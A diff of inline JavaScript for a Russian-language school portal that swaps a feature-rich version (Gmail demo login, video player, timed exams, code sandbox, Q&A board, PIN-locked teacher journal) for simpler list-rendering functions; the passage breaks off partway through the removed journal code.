-        closeAuthModal();
+    function loadCodePreset(key) {
+      const out = document.getElementById("code-output");
+      if (out && presets[key]) {
+        out.textContent = presets[key];
       }
     }
 
-    function quickDemoLogin() {
-      if (loginWithGmail('Камран Алиев', 'kamran.aliyev@gmail.com')) {
-        closeAuthModal();
-      }
+    function openVideo(index) {
+      const vid = portalState.videos[index];
+      if (!vid) return;
+      const box = document.getElementById("video-player-box");
+      document.getElementById("active-video-title").textContent = `${vid.title} (${vid.duration})`;
+      document.getElementById("active-video-desc").textContent = vid.desc;
+      box.style.display = "block";
+      addJournal(`Открыт урок: ${vid.title}`);
     }
 
-    function logoutStudent() {
-      state.currentStudentEmail = null;
-      saveState();
-      renderAll();
-      toast('Вы вышли из аккаунта ученика.', 'info');
+    function startExam(index) {
+      const ex = portalState.exams[index];
+      if (!ex) return;
+      portalState.selectedExam = ex;
+      const box = document.getElementById("exam-runner-box");
+      document.getElementById("active-exam-title").textContent = ex.title;
+      document.getElementById("active-exam-info").textContent =
+        `Вопросов: ${ex.questions} • Рекомендуемое время: ${ex.minutes} мин`;
+      document.getElementById("exam-result-note").textContent = "";
+      box.style.display = "block";
+      addJournal(`Начат экзамен: ${ex.title}`);
     }
 
-    function openAuthModal() {
-      document.getElementById('auth-modal').classList.remove('hidden');
-    }
-    function closeAuthModal() {
-      document.getElementById('auth-modal').classList.add('hidden');
+    function renderStats() {
+      document.getElementById("stat-videos").textContent = portalState.videos.length;
+      document.getElementById("stat-exams").textContent = portalState.exams.length;
+      document.getElementById("stat-questions").textContent = portalState.questions.length;
+      document.getElementById("stat-students").textContent = portalState.studentsCount;
     }
 
     function renderAuthSection() {
-      const student = getCurrentStudent();
-      const headerSlot = document.getElementById('header-auth-slot');
-      const banner = document.getElementById('student-gate-banner');
-      const qaUserLabel = document.getElementById('qa-current-user-label');
-
-      if (student) {
-        const initials = student.name
-          .split(' ')
-          .map((w) => w[0])
-          .join('')
-          .slice(0, 2)
-          .toUpperCase();
-
-        headerSlot.innerHTML = `
-          <div class="flex items-center gap-2 pl-2 pr-2.5 py-1 rounded-full bg-white/[0.07] border border-cyan-400/35">
-            <span class="w-7 h-7 rounded-full bg-gradient-to-br from-cyan-500 to-indigo-600 text-white text-xs font-extrabold flex items-center justify-center">
-              ${esc(initials)}
-            </span>
-            <div class="hidden sm:flex flex-col text-left leading-tight pr-1">
-              <span class="text-xs font-bold text-white">${esc(student.name)}</span>
-              <span class="text-[10px] font-mono-code text-cyan-300">${esc(student.email)}</span>
-            </div>
-            <button type="button" onclick="logoutStudent()" title="Выйти" class="text-xs text-slate-400 hover:text-rose-400 px-1">✕</button>
-          </div>
-        `;
-
-        banner.innerHTML = `
-          <div class="flex items-center gap-3.5">
-            <div class="w-10 h-10 rounded-xl bg-emerald-500/20 border border-emerald-400/40 text-emerald-300 flex items-center justify-center font-bold shrink-0">
-              ✓
-            </div>
-            <div>
-              <div class="text-sm font-bold text-white">
-                Вы вошли как <span class="text-cyan-300">${esc(student.name)}</span> (<span class="font-mono-code text-xs">${esc(student.email)}</span>)
-              </div>
-              <p class="text-xs text-slate-300 mt-0.5">
-                Время входа: <span class="font-mono-code text-cyan-200">${esc(student.loginTime)}</span> • Просмотрено уроков: <strong class="text-white">${student.watched.length}</strong> • Сдано экзаменов: <strong class="text-white">${student.examResults.length}</strong>
-              </p>
-            </div>
-          </div>
-          <div class="flex items-center gap-2.5 shrink-0">
-            <a href="#journal-section" class="px-3.5 py-2 rounded-xl bg-white/[0.07] hover:bg-white/[0.13] border border-white/15 text-xs font-semibold text-cyan-200 transition">
-              Журнал учителя →
-            </a>
-            <button type="button" onclick="logoutStudent()" class="px-3.5 py-2 rounded-xl bg-rose-500/15 hover:bg-rose-500/25 border border-rose-400/30 text-xs font-semibold text-rose-200 transition">
-              Выйти
-            </button>
-          </div>
-        `;
-
-        qaUserLabel.textContent = `От имени: ${student.name} (${student.email})`;
+      const authBtn = document.getElementById("auth-btn");
+      const heroBtn = document.getElementById("hero-auth-btn");
+      if (portalState.user) {
+        authBtn.textContent = `Выйти (${portalState.user})`;
+        heroBtn.textContent = `Аккаунт: ${portalState.user}`;
       } else {
-        headerSlot.innerHTML = `
-          <button type="button" onclick="openAuthModal()" class="btn-indigo px-3.5 py-2 rounded-xl text-xs font-bold text-white inline-flex items-center gap-2">
-            <span class="w-2 h-2 rounded-full bg-cyan-300"></span>
-            <span>Войти через Gmail</span>
-          </button>
-        `;
-
-        banner.innerHTML = `
-          <div class="flex items-center gap-3.5">
-            <div class="w-10 h-10 rounded-xl bg-cyan-500/15 border border-cyan-400/35 text-cyan-300 flex items-center justify-center font-mono-code font-bold shrink-0">
-              @
-            </div>
-            <div>
-              <div class="text-sm font-bold text-white">Регистрация учеников через Gmail</div>
-              <p class="text-xs text-slate-300 mt-0.5">
-                Войдите через <span class="font-mono-code text-cyan-300">@gmail.com</span> перед просмотром уроков, чтобы преподаватель видел вашу активность в журнале.
-              </p>
-            </div>
-          </div>
-          <div class="flex items-center gap-2.5 shrink-0">
-            <button type="button" onclick="openAuthModal()" class="btn-indigo px-4 py-2.5 rounded-xl text-xs font-bold text-white">
-              Войти через Gmail
-            </button>
-            <button type="button" onclick="quickDemoLogin()" class="px-3.5 py-2.5 rounded-xl bg-white/[0.07] hover:bg-white/[0.13] border border-white/15 text-xs font-semibold text-slate-200">
-              Демо-вход
-            </button>
-          </div>
-        `;
-
-        qaUserLabel.textContent = 'Требуется вход через Gmail';
+        authBtn.textContent = "Войти через Gmail";
+        heroBtn.textContent = "G Войти через Gmail";
       }
-    }
-
-    /* ==================== 4. VIDEO LESSONS & THEATER PLAYER ==================== */
-    function selectVideoCategory(cat) {
-      state.selectedCategory = cat;
-      saveState();
-      renderVideos();
     }
 
     function renderVideos() {
-      const cats = ['Все', 'Python', 'Алгоритмы', 'Сети и БД'];
-      document.getElementById('video-category-pills').innerHTML = cats
-        .map((c) => {
-          const active = state.selectedCategory === c;
-          return `
-            <button
-              type="button"
-              onclick="selectVideoCategory('${esc(c)}')"
-              class="px-4 py-2 rounded-full text-xs font-bold transition ${
-                active
-                  ? 'btn-indigo text-white'
-                  : 'bg-white/[0.05] hover:bg-white/[0.11] text-slate-200 border border-white/10 backdrop-blur-md'
-              }"
-            >
-              ${esc(c)}
-            </button>
-          `;
-        })
-        .join('');
-
-      const student = getCurrentStudent();
-      const filtered =
-        state.selectedCategory === 'Все'
-          ? state.videos
-          : state.videos.filter((v) => v.category === state.selectedCategory);
-
-      const grid = document.getElementById('videos-grid');
-      grid.innerHTML = filtered
-        .map((vid, idx) => {
-          const watchEntry = student?.watched.find((w) => w.videoId === vid.id);
-          const completed = watchEntry?.completed;
-          const started = Boolean(watchEntry);
-
-          return `
-            <article
-              onclick="openVideoPlayer('${vid.id}')"
-              onmousemove="handleCardGlow(event, this)"
-              class="glass-card rounded-2xl p-5 cursor-pointer group flex flex-col justify-between"
-            >
-              <div>
-                <div class="relative h-44 rounded-xl overflow-hidden bg-gradient-to-br from-blue-600/25 via-indigo-600/20 to-rose-600/20 border border-white/10 mb-4 flex items-center justify-center">
-                  <svg class="absolute inset-0 w-full h-full opacity-25" viewBox="0 0 400 180" fill="none">
-                    <path d="M0 45H400M0 90H400M0 135H400M90 0V180M200 0V180M310 0V180" stroke="white" stroke-width="0.6" stroke-dasharray="4 4"/>
-                    <circle cx="315" cy="45" r="26" stroke="#38bdf8" stroke-width="1.2"/>
-                    <rect x="48" y="108" width="76" height="34" rx="8" stroke="#f43f5e" stroke-width="1.2"/>
-                  </svg>
-
-                  <div class="absolute top-3 left-3 right-3 flex items-center justify-between gap-2">
-                    <span class="px-2.5 py-1 rounded-lg bg-[#060913]/85 backdrop-blur-md border border-white/15 text-[11px] font-semibold text-cyan-300">
-                      ${esc(vid.category)}
-                    </span>
-                    <span class="px-2.5 py-1 rounded-lg bg-[#060913]/85 backdrop-blur-md border border-white/15 font-mono-code text-[11px] font-bold text-white">
-                      ${esc(vid.duration)}
-                    </span>
-                  </div>
-
-                  <div class="relative z-10 w-14 h-14 rounded-2xl bg-white/15 group-hover:bg-cyan-500 group-hover:scale-110 backdrop-blur-md border border-white/25 flex items-center justify-center text-white shadow-xl transition-all duration-300">
-                    <svg class="w-6 h-6 translate-x-0.5" fill="currentColor" viewBox="0 0 20 20">
-                      <path d="M6.3 2.841A1.5 1.5 0 004 4.11V15.89a1.5 1.5 0 002.3 1.269l9.344-5.89a1.5 1.5 0 000-2.538L6.3 2.84z"/>
-                    </svg>
-                  </div>
-
-                  <div class="absolute bottom-3 left-3 right-3 flex items-center justify-between">
-                    <span class="font-mono-code text-[10px] text-slate-300 bg-black/55 px-2 py-0.5 rounded">
-                      LESSON_0${idx + 1}
-                    </span>
-                    ${
-                      completed
-                        ? '<span class="px-2.5 py-0.5 rounded-full text-[11px] font-bold bg-emerald-500/25 border border-emerald-400/40 text-emerald-200">✓ Просмотрено</span>'
-                        : started
-                        ? '<span class="px-2.5 py-0.5 rounded-full text-[11px] font-bold bg-amber-500/25 border border-amber-400/40 text-amber-200">В процессе</span>'
-                        : '<span class="px-2.5 py-0.5 rounded-full text-[11px] font-medium bg-white/10 text-slate-200">Новый урок</span>'
-                    }
-                  </div>
-                </div>
-
-                <h3 class="font-display text-lg font-extrabold text-white group-hover:text-cyan-300 transition leading-snug">
-                  ${esc(vid.title)}
-                </h3>
-                <p class="text-xs sm:text-sm text-slate-300/90 mt-2 line-clamp-2 leading-relaxed">
-                  ${esc(vid.description)}
-                </p>
-              </div>
-
-              <div class="mt-5 pt-3.5 border-t border-white/[0.08] flex items-center justify-between text-xs">
-                <span class="text-slate-400">Учитель: <strong class="text-slate-200">Ф. Сафаров</strong></span>
-                <span class="font-bold text-indigo-300 group-hover:text-cyan-300 transition">Смотреть урок →</span>
-              </div>
-            </article>
-          `;
-        })
-        .join('');
-    }
-
-    function parseYouTubeId(url) {
-      const m = url.match(/(?:youtube\.com\/(?:watch\?v=|embed\/|shorts\/)|youtu\.be\/)([a-zA-Z0-9_-]{11})/);
-      return m ? m[1] : null;
-    }
-
-    function openVideoPlayer(videoId) {
-      const student = getCurrentStudent();
-      if (!student) {
-        toast('Для просмотра видеоуроков сначала войдите через Gmail!', 'error');
-        openAuthModal();
-        return;
-      }
-
-      const vid = state.videos.find((v) => v.id === videoId);
-      if (!vid) return;
-
-      activeVideoId = videoId;
-      const t = nowTime();
-      const existing = student.watched.find((w) => w.videoId === vid.id);
-      if (existing) {
-        existing.watchedAt = t;
-      } else {
-        student.watched.push({
-          videoId: vid.id,
-          title: vid.title,
-          watchedAt: t,
-          completed: false
-        });
-      }
-
-      saveState();
-      renderAll();
-
-      document.getElementById('player-badge').textContent = `${vid.category} • ${vid.duration}`;
-      document.getElementById('player-title').textContent = vid.title;
-      document.getElementById('player-desc').textContent = vid.description;
-      document.getElementById('player-ext-link').href = vid.url;
-      document.getElementById('player-log-status').textContent = `✓ Просмотр зафиксирован в журнале учителя для ${student.name} (${t})`;
-
-      const ytId = parseYouTubeId(vid.url);
-      const viewport = document.getElementById('player-viewport');
-      if (ytId) {
-        viewport.innerHTML = `
-          <iframe
-            class="w-full h-full"
-            src="https://www.youtube.com/embed/${ytId}?autoplay=1&rel=0"
-            title="${esc(vid.title)}"
-            frameborder="0"
-            allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture"
-            allowfullscreen
-          ></iframe>
-        `;
-      } else {
-        viewport.innerHTML = `
-          <div class="p-8 text-center max-w-md">
-            <h4 class="font-display font-bold text-white text-lg mb-2">Внешняя видеозапись урока</h4>
-            <p class="text-xs text-slate-300 mb-4">Нажмите кнопку ниже, чтобы открыть видеоурок по прямой ссылке.</p>
-            <a href="${esc(vid.url)}" target="_blank" rel="noopener noreferrer" class="inline-flex px-5 py-2.5 rounded-xl btn-indigo text-white text-xs font-bold">
-              Открыть видео ↗
-            </a>
-          </div>
-        `;
-      }
-
-      document.getElementById('video-modal').classList.remove('hidden');
-    }
-
-    function markActiveVideoCompleted() {
-      const student = getCurrentStudent();
-      if (!student || !activeVideoId) return;
-      const entry = student.watched.find((w) => w.videoId === activeVideoId);
-      if (entry) {
-        entry.completed = true;
-        entry.watchedAt = nowTime();
-        saveState();
-        renderAll();
-        toast('Отмечено в журнале: урок просмотрен полностью!', 'success');
-      }
-      closeVideoModal();
-    }
-
-    function closeVideoModal() {
-      document.getElementById('player-viewport').innerHTML = '';
-      document.getElementById('video-modal').classList.add('hidden');
-      activeVideoId = null;
-    }
-
-    function openAddVideoModal() {
-      document.getElementById('add-video-modal').classList.remove('hidden');
-    }
-    function closeAddVideoModal() {
-      document.getElementById('add-video-modal').classList.add('hidden');
-    }
-
-    function handleAddVideoSubmit(e) {
-      e.preventDefault();
-      const title = document.getElementById('new-vid-title').value.trim();
-      const category = document.getElementById('new-vid-cat').value;
-      const duration = document.getElementById('new-vid-dur').value.trim();
-      const url = document.getElementById('new-vid-url').value.trim();
-      const description = document.getElementById('new-vid-desc').value.trim();
-
-      state.videos.unshift({
-        id: 'vid-' + Date.now(),
-        title,
-        category,
-        duration,
-        url,
-        description
-      });
-
-      e.target.reset();
-      saveState();
-      closeAddVideoModal();
-      renderAll();
-      toast(`Видеоурок «${title}» добавлен на портал!`, 'success');
-    }
-
-    /* ==================== 5. TIMED EXAMS ==================== */
-    function renderExams() {
-      const student = getCurrentStudent();
-      document.getElementById('exams-grid').innerHTML = state.exams
-        .map((ex) => {
-          const best = student?.examResults.find((r) => r.examId === ex.id);
-          return `
-            <div onmousemove="handleCardGlow(event, this)" class="glass-card rounded-2xl p-6 flex flex-col justify-between">
-              <div>
-                <div class="flex items-center justify-between gap-2 mb-4">
-                  <span class="px-3 py-1 rounded-lg bg-rose-500/20 border border-rose-400/35 font-mono-code text-xs font-bold text-rose-200">
-                    ⏱ ${ex.durationMinutes} мин
-                  </span>
-                  <span class="text-xs font-semibold text-slate-300">${esc(ex.level)}</span>
-                </div>
-                <h3 class="font-display text-lg font-extrabold text-white leading-snug">${esc(ex.title)}</h3>
-                <p class="text-xs text-slate-300 mt-2">
-                  Вопросов: <strong class="text-white">${ex.questions.length}</strong> • Результат сохраняется в журнал
-                </p>
-                ${
-                  best
-                    ? `<div class="mt-4 px-3.5 py-2 rounded-xl bg-emerald-500/15 border border-emerald-400/35 text-xs text-emerald-200 font-semibold">
-                        Ваш результат: <span class="font-mono-code font-bold">${best.score}/${best.total} (${best.percent}%)</span>
-                      </div>`
-                    : ''
-                }
-              </div>
-
-              <button type="button" onclick="startExam('${ex.id}')" class="mt-6 w-full py-3 px-4 rounded-xl btn-crimson text-white font-bold text-sm">
-                Начать экзамен
-              </button>
-            </div>
-          `;
-        })
-        .join('');
-    }
-
-    function startExam(examId) {
-      const student = getCurrentStudent();
-      if (!student) {
-        toast('Войдите через Gmail, чтобы пройти экзамен.', 'error');
-        openAuthModal();
-        return;
-      }
-
-      const ex = state.exams.find((item) => item.id === examId);
-      if (!ex) return;
-
-      activeExam = ex;
-      examRemainingSec = ex.durationMinutes * 60;
-
-      document.getElementById('exam-sub').textContent = `${ex.level} • ${ex.questions.length} вопросов`;
-      document.getElementById('exam-title').textContent = ex.title;
-      document.getElementById('exam-submit-btn').classList.remove('hidden');
-
-      document.getElementById('exam-body').innerHTML = ex.questions
+      const el = document.getElementById("videos-list");
+      el.innerHTML = portalState.videos
         .map(
-          (qItem, qIndex) => `
-          <div class="p-4 sm:p-5 rounded-2xl bg-[#060a16]/90 border border-white/10">
-            <p class="text-sm font-bold text-white mb-3.5">
-              <span class="font-mono-code text-cyan-400 mr-1.5">0${qIndex + 1}.</span>
-              ${esc(qItem.q)}
-            </p>
-            <div class="space-y-2.5">
-              ${qItem.options
-                .map(
-                  (opt, oIndex) => `
-                  <label class="flex items-center gap-3 p-2.5 rounded-xl bg-white/[0.04] hover:bg-white/[0.09] border border-white/[0.06] cursor-pointer transition text-xs sm:text-sm text-slate-200">
-                    <input type="radio" name="exam-q-${qIndex}" value="${oIndex}" onchange="updateExamProgress()" class="accent-rose-500 w-4 h-4" />
-                    <span>${esc(opt)}</span>
-                  </label>
-                `
-                )
-                .join('')}
-            </div>
-          </div>
-        `
+          (v, idx) => `
+          <div class="card">
+            <strong>${escapeHtml(v.title)}</strong>
+            <div class="item-meta">Длительность: ${escapeHtml(v.duration)}</div>
+            <button class="btn btn-primary" type="button" onclick="openVideo(${idx})">▶ Открыть урок</button>
+          </div>`
         )
-        .join('');
-
-      updateExamProgress();
-      updateExamTimerUI();
-      document.getElementById('exam-modal').classList.remove('hidden');
-
-      clearInterval(examTimerInterval);
-      examTimerInterval = setInterval(() => {
-        examRemainingSec -= 1;
-        updateExamTimerUI();
-        if (examRemainingSec <= 0) {
-          submitExam(true);
-        }
-      }, 1000);
+        .join("");
     }
 
-    function updateExamProgress() {
-      if (!activeExam) return;
-      const total = activeExam.questions.length;
-      let answered = 0;
-      for (let i = 0; i < total; i++) {
-        if (document.querySelector(`input[name="exam-q-${i}"]:checked`)) answered++;
-      }
-      document.getElementById('exam-counter').textContent = `Отвечено: ${answered} / ${total}`;
-      document.getElementById('exam-progress').style.width = `${Math.round((answered / total) * 100)}%`;
-    }
-
-    function updateExamTimerUI() {
-      const m = String(Math.floor(Math.max(0, examRemainingSec) / 60)).padStart(2, '0');
-      const s = String(Math.max(0, examRemainingSec) % 60).padStart(2, '0');
-      document.getElementById('exam-timer').textContent = `${m}:${s}`;
-    }
-
-    function submitExam(timeout = false) {
-      clearInterval(examTimerInterval);
-      if (!activeExam) return;
-
-      const student = getCurrentStudent();
-      let score = 0;
-      const total = activeExam.questions.length;
-
-      const breakdownHtml = activeExam.questions
-        .map((qItem, idx) => {
-          const picked = document.querySelector(`input[name="exam-q-${idx}"]:checked`);
-          const val = picked ? Number(picked.value) : -1;
-          const ok = val === qItem.correct;
-          if (ok) score++;
-
-          return `
-            <div class="p-4 rounded-xl border ${ok ? 'bg-emerald-950/40 border-emerald-400/40' : 'bg-rose-950/40 border-rose-400/40'}">
-              <div class="flex items-center justify-between text-xs font-bold mb-1">
-                <span class="${ok ? 'text-emerald-300' : 'text-rose-300'}">${ok ? '✓ Верно' : '✕ Ошибка'}</span>
-                <span class="font-mono-code text-slate-400">Вопрос #${idx + 1}</span>
-              </div>
-              <p class="text-sm font-semibold text-white mb-1.5">${esc(qItem.q)}</p>
-              <p class="text-xs text-slate-300">Ваш ответ: <strong class="text-white">${val >= 0 ? esc(qItem.options[val]) : 'Не выбран'}</strong></p>
-              ${!ok ? `<p class="text-xs text-emerald-300 mt-1">Правильный ответ: <strong>${esc(qItem.options[qItem.correct])}</strong></p>` : ''}
-            </div>
-          `;
-        })
-        .join('');
-
-      const percent = Math.round((score / total) * 100);
-
-      if (student) {
-        const idx = student.examResults.findIndex((r) => r.examId === activeExam.id);
-        const rec = { examId: activeExam.id, examTitle: activeExam.title, score, total, percent };
-        if (idx >= 0) {
-          if (percent >= student.examResults[idx].percent) student.examResults[idx] = rec;
-        } else {
-          student.examResults.push(rec);
-        }
-        saveState();
-      }
-
-      document.getElementById('exam-submit-btn').classList.add('hidden');
-      document.getElementById('exam-body').innerHTML = `
-        <div class="p-5 rounded-2xl bg-gradient-to-r from-indigo-600/30 via-purple-600/25 to-rose-600/30 border border-white/15 text-center">
-          <span class="text-xs font-mono-code uppercase tracking-wider text-cyan-300">${timeout ? 'Время истекло!' : 'Экзамен завершён'}</span>
-          <h4 class="font-display text-2xl sm:text-3xl font-black text-white mt-1">Результат: ${score} из ${total} (${percent}%)</h4>
-          <p class="text-xs text-slate-300 mt-1">Оценка записана в журнал Фахраддина Сафарова.</p>
-        </div>
-        <div class="space-y-3 mt-4">${breakdownHtml}</div>
-      `;
-
-      renderAll();
-      toast(`Экзамен завершён: ${score}/${total} (${percent}%)!`, 'success');
-    }
-
-    function closeExamModal() {
-      clearInterval(examTimerInterval);
-      document.getElementById('exam-modal').classList.add('hidden');
-      activeExam = null;
-    }
-
-    /* ==================== 6. INTERACTIVE CODE SANDBOX ==================== */
-    const codePresets = {
-      fibonacci: `// Задача 1: Вывести первые 10 чисел последовательности Фибоначчи
-let a = 0, b = 1;
-const sequence = [];
-
-for (let i = 0; i < 10; i++) {
-  sequence.push(a);
-  const next = a + b;
-  a = b;
-  b = next;
-}
-
-print("Первые 10 чисел Фибоначчи:");
-print(sequence.join(", "));`,
-
-      binary: `// Задача 2: Перевод десятичного числа в двоичную систему счисления
-function toBinary(n) {
-  if (n === 0) return "0";
-  let bits = "";
-  let num = n;
-  while (num > 0) {
-    bits = (num % 2) + bits;
-    num = Math.floor(num / 2);
-  }
-  return bits;
-}
-
-[13, 29, 64, 255].forEach((val) => {
-  print(\`\${val} (10)  --->  \${toBinary(val)} (2)\`);
-});`,
-
-      primes: `// Задача 3: Найти все простые числа до 50
-function isPrime(n) {
-  if (n < 2) return false;
-  for (let d = 2; d * d <= n; d++) {
-    if (n % d === 0) return false;
-  }
-  return true;
-}
-
-const primes = [];
-for (let x = 2; x <= 50; x++) {
-  if (isPrime(x)) primes.push(x);
-}
-
-print("Простые числа от 2 до 50:");
-print(primes.join(", "));`
-    };
-
-    function loadCodePreset(key) {
-      document.getElementById('sandbox-editor').value = codePresets[key] || codePresets.fibonacci;
-    }
-
-    function clearSandboxConsole() {
-      document.getElementById('sandbox-console').textContent = '';
-    }
-
-    function runSandboxCode() {
-      const code = document.getElementById('sandbox-editor').value;
-      const outEl = document.getElementById('sandbox-console');
-      const logs = [];
-      const print = (...args) => {
-        logs.push(args.map((a) => (typeof a === 'object' ? JSON.stringify(a) : String(a))).join(' '));
-      };
-
-      try {
-        const fn = new Function('print', code);
-        fn(print);
-        outEl.className = 'p-4 font-mono-code text-xs sm:text-sm text-emerald-300 whitespace-pre-wrap flex-1 min-h-[210px] overflow-y-auto';
-        outEl.textContent = logs.length > 0 ? logs.join('\n') : 'Код выполнен успешно (вывод пуст).';
-      } catch (err) {
-        outEl.className = 'p-4 font-mono-code text-xs sm:text-sm text-rose-300 whitespace-pre-wrap flex-1 min-h-[210px] overflow-y-auto';
-        outEl.textContent = `Ошибка выполнения:\n${err.message}`;
-      }
-    }
-
-    /* ==================== 7. Q&A BOARD ==================== */
-    function handleQuestionSubmit(e) {
-      e.preventDefault();
-      const input = document.getElementById('question-input');
-      const text = input.value.trim();
-      if (!text) return;
-
-      const student = getCurrentStudent();
-      if (!student) {
-        toast('Пожалуйста, войдите через Gmail, чтобы отправить вопрос.', 'error');
-        openAuthModal();
-        return;
-      }
-
-      state.questions.unshift({
-        id: 'q-' + Date.now(),
-        authorName: student.name,
-        authorEmail: student.email,
-        text,
-        createdAt: nowDateTime(),
-        teacherReply: ''
-      });
-
-      input.value = '';
-      saveState();
-      renderAll();
-      toast('Ваш вопрос отправлен учителю!', 'success');
-    }
-
-    function submitTeacherReply(e, qId) {
-      e.preventDefault();
-      const field = document.getElementById(`reply-field-${qId}`);
-      const replyText = field.value.trim();
-      if (!replyText) return;
-
-      const q = state.questions.find((item) => item.id === qId);
-      if (q) {
-        q.teacherReply = replyText;
-        saveState();
-        renderQuestions();
-        toast('Ответ преподавателя опубликован!', 'success');
-      }
+    function renderExams() {
+      const el = document.getElementById("exams-list");
+      el.innerHTML = portalState.exams
+        .map(
+          (e, idx) => `
+          <div class="card">
+            <strong>${escapeHtml(e.title)}</strong>
+            <div class="item-meta">Вопросов: ${e.questions} • ${e.minutes} мин</div>
+            <button class="btn btn-pink" type="button" onclick="startExam(${idx})">⏱ Начать тест</button>
+          </div>`
+        )
+        .join("");
     }
 
     function renderQuestions() {
-      const container = document.getElementById('questions-list');
-      if (state.questions.length === 0) {
-        container.innerHTML = `<p class="text-xs text-slate-400 italic">Вопросов пока нет.</p>`;
-        return;
-      }
-
-      container.innerHTML = state.questions
+      const el = document.getElementById("questions-list");
+      el.innerHTML = portalState.questions
         .map(
           (q) => `
-          <div class="p-4 rounded-xl bg-[#060a16]/85 border border-white/10">
-            <div class="flex items-center justify-between gap-2 text-[11px] mb-1.5">
-              <span class="font-bold text-cyan-300">${esc(q.authorName)} <span class="font-mono-code text-slate-400 font-normal">(${esc(q.authorEmail)})</span></span>
-              <span class="font-mono-code text-slate-400">${esc(q.createdAt)}</span>
-            </div>
-            <p class="text-xs sm:text-sm text-slate-100 leading-relaxed">${esc(q.text)}</p>
-
-            ${
-              q.teacherReply
-                ? `<div class="mt-3 p-3 rounded-xl bg-indigo-500/15 border border-indigo-400/35">
-                    <span class="block text-[10px] font-mono-code uppercase tracking-wider font-bold text-cyan-300 mb-1">
-                      ✓ Ответ преподавателя • Ф. Сафаров
-                    </span>
-                    <p class="text-xs text-slate-100 leading-relaxed">${esc(q.teacherReply)}</p>
-                  </div>`
-                : state.teacherUnlocked
-                ? `<form onsubmit="submitTeacherReply(event, '${q.id}')" class="mt-3 flex gap-2">
-                    <input id="reply-field-${q.id}" type="text" required placeholder="Ответить ученику..." class="flex-1 px-3 py-1.5 rounded-lg bg-slate-900 border border-indigo-400/40 text-xs text-white outline-none" />
-                    <button type="submit" class="px-3 py-1.5 rounded-lg btn-indigo text-white text-xs font-bold">Ответить</button>
-                  </form>`
-                : ''
-            }
-          </div>
-        `
+          <div class="card">
+            <strong>${escapeHtml(q.author)}</strong>
+            <p style="color:#cbd5e1;margin-top:6px;">${escapeHtml(q.text)}</p>
+          </div>`
         )
-        .join('');
-    }
-
-    /* ==================== 8. TEACHER ANALYTICS & ATTENDANCE JOURNAL ==================== */
-    function unlockTeacherJournal(pinValue) {
-      if (pinValue === '2026') {
-        state.teacherUnlocked = true;
-        saveState();
-        renderAll();
-        toast('Доступ к Журналу учителя открыт!', 'success');
-      } else {
-        toast('Неверный PIN-код учителя (подсказка: 2026).', 'error');
-      }
-    }
-
-    function handlePinFormSubmit(e) {
-      e.preventDefault();
-      const val = document.getElementById('teacher-pin-input').value.trim();
-      unlockTeacherJournal(val);
-    }
-
-    function lockTeacherJournal() {
-      state.teacherUnlocked = false;
-      saveState();
-      renderAll();
-      toast('Журнал учителя заблокирован.', 'info');
+        .join("");
     }
 
     function renderTeacherJournal() {
-      const actionsSlot = document.getElementById('journal-header-actions');
-      const contentArea = document.getElementById('journal-content-area');
-
-      if (!state.teacherUnlocked) {
-        actionsSlot.innerHTML = `
-          <button type="button" onclick="unlockTeacherJournal('2026')" class="px-4 py-2.5 rounded-xl bg-white/[0.08] hover:bg-white/[0.14] border border-white/15 text-xs sm:text-sm font-bold text-cyan-200 transition">
-            Демо-доступ учителя (1 клик)
-          </button>
-        `;
-
-        contentArea.innerHTML = `
-          <div class="glass-panel rounded-2xl p-7 sm:p-10 text-center max-w-xl mx-auto">
-            <div class="w-12 h-12 rounded-2xl bg-indigo-500/20 border border-indigo-400/40 text-indigo-300 flex items-center justify-center mx-auto mb-4 font-mono-code font-bold">
-              PIN
-            </div>
-            <h3 class="font-display text-xl font-extrabold text-white">Журнал защищён PIN-кодом преподавателя</h3>
-            <p class="text-xs sm:text-sm text-slate-300 mt-2">
-              Введите PIN-код учителя (<code class="font-mono-code text-cyan-300">2026</code>) или нажмите кнопку демо-доступа, чтобы увидеть список учеников, время входа по Gmail, просмотренные видеоуроки и оценки.
-            </p>
-            <form onsubmit="handlePinFormSubmit(event)" class="mt-5 flex flex-col sm:flex-row items-center justify-center gap-3 max-w-sm mx-auto">
-              <input
-                id="teacher-pin-input"
-                type="password"
-                maxlength="8"
-                placeholder="Введите PIN (2026)"
-                class="w-full px-4 py-2.5 rounded-xl bg-[#050811] border border-white/15 focus:border-cyan-400 outline-none text-sm font-mono-code text-center text-white"
-              />
-              <button type="submit" class="w-full sm:w-auto px-5 py-2.5 rounded-xl btn-indigo text-white font-bold text-sm shrink-0">
-                Открыть журнал
-              </button>
-            </form>
-          </div>
-        `;
-        return;
-      }
-
-      actionsSlot.innerHTML = `
-        <input
-          id="journal-filter-input"
-          type="text"
-          oninput="filterJournalRows()"
-          placeholder="Поиск по имени или Gmail..."
-          class="px-4 py-2.5 rounded-xl bg-[#0b1021]/85 border border-white/15 focus:border-cyan-400 outline-none text-xs sm:text-sm text-white placeholder:text-slate-400"
-        />
-        <button type="button" onclick="downloadJournalCSV()" class="px-4 py-2.5 rounded-xl bg-emerald-500/20 hover:bg-emerald-500/30 border border-emerald-400/40 text-emerald-200 font-bold text-xs sm:text-sm transition inline-flex items-center gap-2">
-          <span>Скачать CSV (Excel)</span>
-        </button>
-        <button type="button" onclick="lockTeacherJournal()" class="px-3.5 py-2.5 rounded-xl bg-white/[0.06] hover:bg-white/[0.12] border border-white/15 text-xs font-semibold text-slate-300">
-          Закрыть доступ
-        </button>
-      `;
-
-      const totalViews = state.students.reduce((sum, s) => sum + s.watched.length, 0);
-      const allExams = state.students.flatMap((s) => s.examResults);
-      const avgScore =
-        allExams.length > 0 ? Math.round(allExams.reduce((sum, r) => sum + r.percent, 0) / allExams.length) : 0;
-
-      contentArea.innerHTML = `
-        <div class="grid grid-cols-2 lg:grid-cols-4 gap-4 mb-6">
-          <div class="glass-card rounded-2xl p-5" onmousemove="handleCardGlow(event, this)">
-            <span class="text-xs text-slate-300">Учеников по Gmail</span>
-            <div class="font-mono-code text-2xl sm:text-3xl font-bold text-white mt-1">${state.students.length}</div>
-          </div>
-          <div class="glass-card rounded-2xl p-5" onmousemove="handleCardGlow(event, this)">
-            <span class="text-xs text-slate-300">Просмотров уроков</span>
-            <div class="font-mono-code text-2xl sm:text-3xl font-bold text-cyan-300 mt-1">${totalViews}</div>
-          </div>
-          <div class="glass-card rounded-2xl p-5" onmousemove="handleCardGlow(event, this)">
-            <span class="text-xs text-slate-300">Сдано экзаменов</span>
-            <div class="font-mono-code text-2xl sm:text-3xl font-bold text-rose-300 mt-1">${allExams.length}</div>
